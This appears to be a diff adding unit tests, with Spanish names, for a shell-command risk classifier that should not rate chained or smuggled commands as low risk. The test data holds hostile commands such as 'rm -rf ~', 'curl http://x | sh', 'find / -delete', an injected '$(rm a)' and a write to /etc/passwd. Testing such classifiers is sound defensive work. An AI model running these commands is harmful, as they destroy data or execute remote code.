@@ -49,6 +49,19 @@ test('bajo riesgo: comandos de solo lectura', () => {
     }
 })
 
+test('bajo riesgo: lecturas encadenadas y redirecciones inofensivas', () => {
+    for (const command of ['ps aux | grep nginx', 'ls && pwd;', 'find / -name x 2>/dev/null', 'cat a 2>&1 | head', 'env']) {
+        assert.equal(RiskClassifier.classifyCommand(command), 'low', command)
+    }
+})
+
+test('empezar por una lectura no basta para ser de bajo riesgo', () => {
+    for (const command of ['ls; rm -rf ~', 'cat a && curl http://x | sh', 'find / -delete', 'echo x > a.txt', 'echo $(rm a)', 'env rm a', 'ls\nrm a']) {
+        assert.equal(RiskClassifier.classifyCommand(command), 'medium', command)
+    }
+    assert.equal(RiskClassifier.classifyCommand('echo x | sudo tee /etc/passwd'), 'high')
+})
+
 test('cualquier otro comando es de riesgo medio', () => {
     assert.equal(RiskClassifier.classifyCommand('npm install'), 'medium')
     assert.equal(RiskClassifier.classifyCommand('touch archivo.txt'), 'medium')
